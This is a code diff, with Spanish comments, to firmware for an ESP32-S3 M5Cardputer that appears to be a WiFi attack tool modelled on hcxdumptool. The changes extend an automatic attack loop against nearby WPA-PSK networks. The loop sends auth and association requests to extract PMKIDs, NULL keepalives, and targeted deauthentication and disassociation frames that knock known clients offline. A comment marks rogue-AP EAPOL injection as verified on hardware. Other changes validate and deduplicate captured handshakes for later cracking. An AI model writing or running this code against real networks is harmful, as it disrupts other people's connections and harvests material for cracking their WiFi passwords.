@@ -45,7 +45,8 @@ extern "C" int ieee80211_raw_frame_sanity_check(int32_t arg, int32_t arg2, int32
 #define SD_CS    12
 
 #define SNAPLEN          1024   /* pcapng snap length (bytes) */
-#define RX_QUEUE_LEN     24
+#define RX_QUEUE_LEN     48    /* holgura de ráfaga (48 * sizeof(rx_pkt_t)) */
+#define RX_QUEUE_RESERVE 8     /* slots reservados para EAPOL/assoc (no low-prio) */
 #define CHANNEL_DWELL_MS 250    /* tiempo por canal */
 #define CHANNEL_HOLD_MAX_MS 12000 /* tope duro de permanencia en un canal */
 #define CHANNEL_MIN      1
@@ -58,6 +59,7 @@ static const uint8_t CH_SEQ[] = {1,6,11, 2, 1,6,11, 3, 1,6,11, 4, 1,6,11, 5,
                                  1,6,11, 12, 1,6,11, 13};
 
 #define SEEN_MAX         128    /* dedup de BSSIDs vistos (log de "nuevo AP") */
+#define BEACON_PREFILTER_MAX 256 /* BSSIDs ya encolados (prefiltro local en rxCallback, anillo FIFO) */
 
 /* Panel ST7789V2 nativo 135x240 + offset_rotation=1 => setRotation(0) = landscape 240x135 */
 #define DISPLAY_ROTATION 0
@@ -71,10 +73,9 @@ static const uint8_t CH_SEQ[] = {1,6,11, 2, 1,6,11, 3, 1,6,11, 4, 1,6,11, 5,
 /* 0 = desactivado (default): el binario NO hace rogue AP.                   */
 /* 1 = activa la respuesta a clientes (probe/auth/assoc + EAPOL M1).         */
 /*                                                                           */
-/* ⚠️ La inyección de la trama de DATOS (EAPOL M1, addr2 = BSSID spoofeado)  */
-/* NO está verificada en ESP32-S3: el driver puede descartarla o enviarla    */
-/* distinto. No asumir que el cliente va a responder M2. Probar en hardware  */
-/* antes de usar esto. Ver también README.                                   */
+/* ✔️ La inyección de la trama de DATOS (EAPOL M1, addr2 = BSSID spoofeado)  */
+/* está verificada en hardware (ESP32-S3): un cliente asociado responde M2.  */
+/* Sigue siendo EXPERIMENTAL y desactivada por default. Ver también README.  */
 /*---------------------------------------------------------------------------*/
 #ifndef APLESS_ROGUE_AP
 #define APLESS_ROGUE_AP 0
@@ -98,6 +99,7 @@ struct rx_pkt_t {
 static QueueHandle_t s_rxQueue = nullptr;
 static fs::File s_outFile;
 static bool     s_captureOpened = false;   /* apertura perezosa del pcapng */
+static volatile bool s_stopCapture = false; /* cierre limpio pedido por tecla ('q') */
 static uint8_t  s_ifaceMac[6] = {0};       /* MAC leída en setup(), usada por writerTask */
 
 static uint32_t s_rxCount     = 0;
@@ -110,6 +112,13 @@ static uint32_t s_txOk        = 0;
 static uint32_t s_txFail      = 0;
 /* AP tracking + ataque automático (estilo hcxdumptool) */
 #define AP_MAX 64
+#define AP_CLIENTS_MAX 4    /* clientes asociados por AP (dedup, FIFO) */
+/* presupuesto de ataque por AP: se deja de re-atacar tras ATTACK_BUDGET_MAX
+ * intentos o cuando ya entregó botín; el contador se resetea cada
+ * ATTACK_BUDGET_RESET_MS sin atacar ese AP. */
+#define ATTACK_BUDGET_MAX      20
+#define ATTACK_BUDGET_RESET_MS 600000   /* 10 min */
+#define DEAUTH_REASON 7                 /* Class 3 frame from nonassociated STA */
 struct ap_entry_t {
     uint8_t  mac[6];
     uint8_t  channel;
@@ -120,8 +129,14 @@ struct ap_entry_t {
     uint32_t last_attack;
     uint32_t last_seen_ms;
     uint32_t last_disassoc;
-    uint8_t  client[6];
-    bool     has_client;
+    uint8_t  clients[AP_CLIENTS_MAX][6];  /* clientes vistos asociados a este BSSID */
+    uint8_t  client_count;
+    uint8_t  gcs[4];       /* RSN group cipher suite (00-0F-AC-XX) */
+    uint8_t  pcs[4];       /* RSN pairwise cipher suite */
+    uint8_t  akm[4];       /* RSN AKM suite */
+    bool     has_rsn;      /* ¿se parsearon los selectores del beacon? */
+    uint16_t attack_count; /* intentos en la ventana de presupuesto */
+    bool     got_loot;     /* ya entregó PMKID o handshake */
 };
 static ap_entry_t s_aps[AP_MAX];
 static int     s_apCount = 0;
@@ -254,6 +269,42 @@ static uint8_t  s_pmkidAp[LOOT_PMKID_MAX][6];
 static int      s_pmkidApCount = 0;
 static uint32_t s_pmkidCount = 0;
 
+/* Tabla chica de M1 vistos (AP, cliente, replay) para validar que un M2 cierra
+ * un handshake real: M2.replay == M1.replay del mismo par. Sobrescrita FIFO. */
+#define M1_SEEN_MAX 32
+struct m1_seen_t {
+    uint8_t  ap[6];
+    uint8_t  client[6];
+    uint64_t replay;
+};
+static m1_seen_t s_m1Seen[M1_SEEN_MAX];
+static int      s_m1SeenCount = 0;
+static int      s_m1SeenNext  = 0;
+
+static bool m1Seen(const uint8_t *ap, const uint8_t *client, uint64_t replay)
+{
+    for (int i = 0; i < s_m1SeenCount; i++) {
+        if (s_m1Seen[i].replay == replay &&
+            memcmp(s_m1Seen[i].ap, ap, 6) == 0 &&
+            memcmp(s_m1Seen[i].client, client, 6) == 0) return true;
+    }
+    return false;
+}
+
+static void rememberM1(const uint8_t *ap, const uint8_t *client, uint64_t replay)
+{
+    if (m1Seen(ap, client, replay)) return;
+    int slot;
+    if (s_m1SeenCount < M1_SEEN_MAX) slot = s_m1SeenCount++;
+    else slot = s_m1SeenNext++ % M1_SEEN_MAX;
+    memcpy(s_m1Seen[slot].ap, ap, 6);
+    memcpy(s_m1Seen[slot].client, client, 6);
+    s_m1Seen[slot].replay = replay;
+}
+
+/* marca el AP como "con botín" para cortar su ataque (definida más abajo) */
+static void markApLoot(const uint8_t *ap_mac);
+
 /* Cuenta botín sobre tramas RX de EAPOL. Independiente del dedup de log. */
 static void countLoot(const rx_pkt_t &pkt)
 {
@@ -262,8 +313,13 @@ static void countLoot(const rx_pkt_t &pkt)
     hcxpcap::eapol_info_t info;
     if (!hcxpcap::parseEapol(pkt.data, pkt.len, info)) return;
 
-    /* pares AP+cliente distintos que llegaron a M2 (handshake usable) */
-    if (info.handshake == 2) {
+    /* registrar el M1 (ANonce del AP) para poder validar el M2 */
+    if (info.handshake == 1) {
+        rememberM1(info.mac_ap, info.mac_client, info.replay_count);
+    }
+
+    /* handshake usable: M2 que cierra un M1 visto del mismo par y replay */
+    if (info.handshake == 2 && m1Seen(info.mac_ap, info.mac_client, info.replay_count)) {
         bool seen = false;
         for (int i = 0; i < s_hsSeenCount; i++) {
             if (memcmp(s_hsSeen[i].ap, info.mac_ap, 6) == 0 &&
@@ -280,6 +336,7 @@ static void countLoot(const rx_pkt_t &pkt)
             }
             s_handshakeCount++;
         }
+        markApLoot(info.mac_ap);
     }
 
     /* APs distintos que entregaron PMKID (dedup por mac_ap) */
@@ -298,6 +355,7 @@ static void countLoot(const rx_pkt_t &pkt)
             }
             s_pmkidCount++;
         }
+        markApLoot(info.mac_ap);
     }
 }
 
@@ -453,7 +511,7 @@ static void rogueApHandleFrame(const uint8_t *frame, uint16_t len)
         }
 
         /* EAPOL M1 como trama de DATOS (addr2 = BSSID spoofeado).
-         * ⚠️ inyección de datos NO verificada en ESP32-S3.
+         * ✔️ inyección de datos verificada en hardware (ESP32-S3).
          * Cooldown + cap: máx ROGUE_M1_MAX_PER_MIN M1 por minuto y cliente. */
         if (now - cl->last_m1_ms >= ROGUE_M1_COOLDOWN_MS) {
             if (now - cl->m1_window_ms >= ROGUE_M1_WINDOW_MS) {
@@ -527,12 +585,47 @@ static void rxCallback(void *buf, wifi_promiscuous_pkt_type_t type)
     if (type == WIFI_PKT_MGMT) rogueApHandleFrame(frame, len);
 #endif
 
-    bool want = false;
+    /* Clasificación con prioridad de encolado:
+     * - alto (SIEMPRE): EAPOL y (re)assoc req.
+     * - bajo (con reserva): beacon y probe-resp. Se descartan si no queda
+     *   holgura por encima de RX_QUEUE_RESERVE, para que una ráfaga de beacons
+     *   no starvee el handshake. */
+    bool want    = false;
+    bool lowPrio = false;
+
     if (type == WIFI_PKT_MGMT) {
         if (subtype == 0x8) {
-            want = true;
             s_beaconCount++;
-        } else if (subtype == 0x4 || subtype == 0x5) {
+            lowPrio = true;
+            /* Prefiltro local: solo el PRIMER beacon de cada BSSID se encola,
+             * para no saturar la cola RX. Set estático y LOCAL a rxCallback
+             * (anillo FIFO, sin techo que deje de registrar). No toca
+             * bssidWritten del writer para no meter una carrera entre tasks. */
+            static uint8_t  rxBeaconSeen[BEACON_PREFILTER_MAX][6];
+            static uint16_t rxBeaconSeenCount = 0;   /* ocupadas (0..MAX) */
+            static uint16_t rxBeaconSeenHead  = 0;   /* próxima posición (ring) */
+            if (len >= 22) {
+                const uint8_t *bssid = frame + 16;
+                bool known = false;
+                for (uint16_t k = 0; k < rxBeaconSeenCount; k++) {
+                    if (memcmp(rxBeaconSeen[k], bssid, 6) == 0) { known = true; break; }
+                }
+                if (!known) {
+                    /* registrar SIEMPRE; si la tabla está llena, sobrescribir
+                     * la entrada más vieja (FIFO con módulo). */
+                    memcpy(rxBeaconSeen[rxBeaconSeenHead], bssid, 6);
+                    rxBeaconSeenHead = (uint16_t)((rxBeaconSeenHead + 1) % BEACON_PREFILTER_MAX);
+                    if (rxBeaconSeenCount < BEACON_PREFILTER_MAX) rxBeaconSeenCount++;
+                    want = true;
+                }
+            }
+        } else if (subtype == 0x5) {
+            /* probe resp: baja prioridad (el writer la deduplica por BSSID) */
+            want = true;
+            lowPrio = true;
+            s_probeCount++;
+        } else if (subtype == 0x4) {
+            /* probe req: encolar siempre (tracking de clientes para el ataque) */
             want = true;
             s_probeCount++;
         } else if (subtype == 0x0 || subtype == 0x2) {
@@ -540,13 +633,19 @@ static void rxCallback(void *buf, wifi_promiscuous_pkt_type_t type)
             want = true;
         }
     } else if (type == WIFI_PKT_DATA) {
-        /* capturar tramas EAPOL (4-way handshake / PMKID) */
+        /* capturar tramas EAPOL (4-way handshake / PMKID): encolar SIEMPRE */
         if (hcxpcap::isEapolFrame(frame, len)) {
             want = true;
             s_eapolCount++;
         }
     }
     if (!want) return;
+
+    /* reserva para EAPOL/assoc: los low-prio se descartan si no hay holgura */
+    if (lowPrio && uxQueueSpacesAvailable(s_rxQueue) <= RX_QUEUE_RESERVE) {
+        s_dropped++;
+        return;
+    }
 
     rx_pkt_t pkt;
     pkt.ts_us    = (uint64_t)esp_timer_get_time();
@@ -718,13 +817,29 @@ static ap_entry_t *findApExisting(const uint8_t *mac)
     return nullptr;
 }
 
-/* asocia un cliente a un AP ya conocido (para el DISASSOC dirigido). */
+/* marca un AP como "con botín" (PMKID o handshake) para cortar su ataque */
+static void markApLoot(const uint8_t *ap_mac)
+{
+    ap_entry_t *ap = findApExisting(ap_mac);
+    if (ap != nullptr) ap->got_loot = true;
+}
+
+/* asocia un cliente a un AP ya conocido (dedup; FIFO si la mini-lista se llena). */
 static void rememberApClient(const uint8_t *ap_mac, const uint8_t *client)
 {
     ap_entry_t *ap = findApExisting(ap_mac);
     if (ap == nullptr) return;
-    memcpy(ap->client, client, 6);
-    ap->has_client = true;
+    for (int i = 0; i < ap->client_count; i++) {
+        if (memcmp(ap->clients[i], client, 6) == 0) return;  /* ya conocido */
+    }
+    if (ap->client_count < AP_CLIENTS_MAX) {
+        memcpy(ap->clients[ap->client_count], client, 6);
+        ap->client_count++;
+    } else {
+        /* lleno: descartar el más viejo (FIFO) */
+        memmove(ap->clients[0], ap->clients[1], (AP_CLIENTS_MAX - 1) * 6);
+        memcpy(ap->clients[AP_CLIENTS_MAX - 1], client, 6);
+    }
 }
 
 static void processBeaconForAttack(const rx_pkt_t &pkt)
@@ -739,6 +854,8 @@ static void processBeaconForAttack(const rx_pkt_t &pkt)
     ap->channel      = freqToChannel(pkt.freq_mhz);
     ap->is_psk       = hcxpcap::beaconIsPsk(pkt.data, pkt.len);
     ap->mfp_required = hcxpcap::mfpRequired(pkt.data, pkt.len);
+    ap->has_rsn      = hcxpcap::extractRsnSelectors(pkt.data, pkt.len,
+                                                     ap->gcs, ap->pcs, ap->akm);
     ap->last_seen_ms = (uint32_t)millis();
     char ssid[33] = {0};
     int slen = hcxpcap::extractSsid(pkt.data, pkt.len, subtype, ssid, sizeof(ssid));
@@ -901,15 +1018,18 @@ static bool cliApWritten(const uint8_t *client, const uint8_t *bssid)
 }
 
 /* dedup de ESCRITURA de EAPOL: una copia por (AP, cliente, mensaje, replay
- * counter). Las retransmisiones exactas (mismo replay, mismo tipo) se
- * descartan para no inflar el pcapng. Tabla separada de eapolAlreadyLogged
- * (que solo evita spam en el log). Evicción LRU como s_apWritten. */
+ * counter); para M1 (hs==1) además se distingue por los primeros 8 bytes del
+ * ANonce, para no descartar un M1 cuyo ANonce es el que matchea un M2. Las
+ * retransmisiones exactas se descartan para no inflar el pcapng. Tabla
+ * separada de eapolAlreadyLogged (que solo evita spam en el log). Evicción
+ * LRU como s_apWritten. */
 #define EAPOL_WRITTEN_MAX 256
 struct eapol_written_key_t {
     uint8_t  ap[6];
     uint8_t  client[6];
     uint8_t  hs;
     uint64_t replay_count;
+    uint8_t  anonce[8];   /* primeros 8 bytes del ANonce (solo hs==1) */
 };
 static eapol_written_key_t s_eapolWritten[EAPOL_WRITTEN_MAX];
 static uint32_t            s_eapolWrittenLast[EAPOL_WRITTEN_MAX];
@@ -920,12 +1040,19 @@ static bool eapolAlreadyWritten(const rx_pkt_t &pkt)
     hcxpcap::eapol_info_t info;
     if (!hcxpcap::parseEapol(pkt.data, pkt.len, info)) return false;
 
+    uint8_t anonce8[8] = {0};
+    if (info.handshake == 1 && info.nonce != nullptr) {
+        memcpy(anonce8, info.nonce, 8);
+    }
+
     uint32_t now = millis();
     for (int i = 0; i < s_eapolWrittenCount; i++) {
         if (s_eapolWritten[i].hs == (uint8_t)info.handshake &&
             s_eapolWritten[i].replay_count == info.replay_count &&
             memcmp(s_eapolWritten[i].ap, info.mac_ap, 6) == 0 &&
-            memcmp(s_eapolWritten[i].client, info.mac_client, 6) == 0) {
+            memcmp(s_eapolWritten[i].client, info.mac_client, 6) == 0 &&
+            (info.handshake != 1 ||
+             memcmp(s_eapolWritten[i].anonce, anonce8, 8) == 0)) {
             s_eapolWrittenLast[i] = now;
             return true;
         }
@@ -944,6 +1071,7 @@ static bool eapolAlreadyWritten(const rx_pkt_t &pkt)
     memcpy(s_eapolWritten[slot].client, info.mac_client, 6);
     s_eapolWritten[slot].hs = (uint8_t)info.handshake;
     s_eapolWritten[slot].replay_count = info.replay_count;
+    memcpy(s_eapolWritten[slot].anonce, anonce8, 8);
     s_eapolWrittenLast[slot] = now;
     return false;
 }
@@ -997,6 +1125,19 @@ static void writerTask(void *arg)
 
     for (;;) {
         if (xQueueReceive(s_rxQueue, &pkt, portMAX_DELAY) != pdTRUE) continue;
+
+        /* cierre limpio pedido por tecla ('q'): el writer es el único dueño de
+         * s_outFile, así que el flush+close se hace acá y loop() espera a que
+         * s_captureOpened quede en false antes de avisar en pantalla. */
+        if (s_stopCapture) {
+            if (s_captureOpened) {
+                s_outFile.flush();
+                s_outFile.close();
+                s_captureOpened = false;
+                Serial.println("pcapng closed (SAFE TO POWER OFF)");
+            }
+            continue;   /* drenar la cola sin escribir más */
+        }
 
         uint64_t tsNs = pkt.ts_us * 1000ULL;
         if (shouldWrite(pkt)) {
@@ -1451,6 +1592,30 @@ void loop()
 
     /* pantalla: dormir a los 30s sin actividad, despertar con cualquier tecla */
     M5Cardputer.update();
+
+    /* cierre limpio: tecla 'q' -> flush+close del pcapng (lo hace writerTask,
+     * dueño de s_outFile) y aviso en pantalla para apagar sin perder el último
+     * bloque a medio escribir. */
+    if (M5Cardputer.Keyboard.isKeyPressed('q') || M5Cardputer.Keyboard.isKeyPressed('Q')) {
+        s_stopCapture = true;
+        uint32_t t0 = millis();
+        while (s_captureOpened && (millis() - t0 < 1000)) {
+            delay(10);
+        }
+        s_screenOn = true;
+        M5Cardputer.Display.wakeup();
+        auto &d = M5Cardputer.Display;
+        d.startWrite();
+        d.fillScreen(TFT_BLACK);
+        d.setTextSize(2);
+        d.setTextColor(TFT_GREEN, TFT_BLACK);
+        d.setCursor(2, 20);
+        d.print("SAFE TO POWER OFF");
+        d.endWrite();
+        Serial.println("SAFE TO POWER OFF");
+        for (;;) { delay(1000); }
+    }
+
     if (M5Cardputer.Keyboard.isChange()) {
         if (!s_screenOn) {
             s_screenOn = true;
@@ -1483,37 +1648,66 @@ void loop()
     }
 
 #if AUTO_ATTACK
-    /* ataque automático: auth + assoc (PMKID AP-less) + disassoc a APs PSK.
-     * Los APs que exigen PMF no reciben disassoc/deauth (se rechaza). */
+    /* ataque automático: auth+assoc (PMKID AP-less) + NULL keepalive + disassoc
+     * y deauth dirigidos a APs PSK. Los APs que exigen PMF no reciben
+     * disassoc/deauth (se rechaza). */
     for (int i = 0; i < s_apCount; i++) {
         ap_entry_t &ap = s_aps[i];
         if (ap.channel != s_channel) continue;
         if (!ap.is_psk) continue;
+        if (ap.essid_len == 0) continue;        /* ESSID oculto: no atacar */
+        if (ap.got_loot) continue;              /* ya entregó PMKID/handshake */
+
+        /* reset del presupuesto de ataque tras ATTACK_BUDGET_RESET_MS sin atacar */
+        if (now - ap.last_attack >= ATTACK_BUDGET_RESET_MS) {
+            ap.attack_count = 0;
+        }
+        if (ap.attack_count >= ATTACK_BUDGET_MAX) continue;
+
         if (now - ap.last_attack < 2000) continue;
         ap.last_attack = now;
 
         uint8_t buf[160];
-        size_t n = hcxpcap::buildAuthReq(buf, ap.mac, s_attackClientMac);
-        esp_wifi_80211_tx(WIFI_IF_STA, buf, n, false);
-
-        n = hcxpcap::buildAssocReq(buf, ap.mac, s_attackClientMac, ap.essid, ap.essid_len);
-        esp_wifi_80211_tx(WIFI_IF_STA, buf, n, false);
-        s_apAtkCount++;
-
         char m[18] = {0};
         macToStr(ap.mac, m);
-        Serial.printf("  ASSOC AP %s ch=%d ssid=%.*s\n", m, ap.channel, ap.essid_len, ap.essid);
+        size_t n;
 
-        /* DISASSOC: saltear APs con PMF requerido. Preferir cliente conocido;
-         * si no hay ninguno, broadcast rate-limiteado (1 cada 5 s por AP). */
+        if (ap.attack_count == 0) {
+            /* primer intento: auth + assoc (con los selectores RSN reales del AP) */
+            n = hcxpcap::buildAuthReq(buf, ap.mac, s_attackClientMac);
+            esp_wifi_80211_tx(WIFI_IF_STA, buf, n, false);
+
+            n = hcxpcap::buildAssocReq(buf, ap.mac, s_attackClientMac,
+                                       ap.essid, ap.essid_len,
+                                       ap.has_rsn ? ap.gcs : nullptr,
+                                       ap.has_rsn ? ap.pcs : nullptr,
+                                       ap.has_rsn ? ap.akm : nullptr);
+            esp_wifi_80211_tx(WIFI_IF_STA, buf, n, false);
+            s_apAtkCount++;
+
+            Serial.printf("  ASSOC AP %s ch=%d ssid=%.*s\n", m, ap.channel, ap.essid_len, ap.essid);
+        }
+
+        /* NULL-function keepalive (best-effort): sostiene la pseudo-sesión y
+         * gatilla el M1 del AP; en ticks siguientes reemplaza auth+assoc. */
+        n = hcxpcap::buildNull(buf, ap.mac, s_attackClientMac);
+        esp_wifi_80211_tx(WIFI_IF_STA, buf, n, false);
+
+        /* DISASSOC + DEAUTH dirigidos: saltear APs con PMF requerido. */
         if (!ap.mfp_required) {
             bool sent = false;
-            if (ap.has_client) {
-                n = hcxpcap::buildDisassoc(buf, ap.client, ap.mac, 8);
+            for (int c = 0; c < ap.client_count; c++) {
+                n = hcxpcap::buildDisassoc(buf, ap.clients[c], ap.mac, 8);
+                esp_wifi_80211_tx(WIFI_IF_STA, buf, n, false);
+                s_cliAtkCount++;
+
+                n = hcxpcap::buildDeauth(buf, ap.clients[c], ap.mac, DEAUTH_REASON);
                 esp_wifi_80211_tx(WIFI_IF_STA, buf, n, false);
                 s_cliAtkCount++;
                 sent = true;
-            } else if (now - ap.last_disassoc >= 5000) {
+            }
+            if (!sent && now - ap.last_disassoc >= 5000) {
+                /* sin clientes conocidos: disassoc broadcast rate-limiteado */
                 static const uint8_t bcast[6] = {0xff, 0xff, 0xff, 0xff, 0xff, 0xff};
                 ap.last_disassoc = now;
                 n = hcxpcap::buildDisassoc(buf, bcast, ap.mac, 8);
@@ -1525,6 +1719,8 @@ void loop()
                 Serial.printf("  DISASSOC CLI %s ch=%d\n", m, ap.channel);
             }
         }
+
+        ap.attack_count++;
     }
 #endif /* AUTO_ATTACK */
 
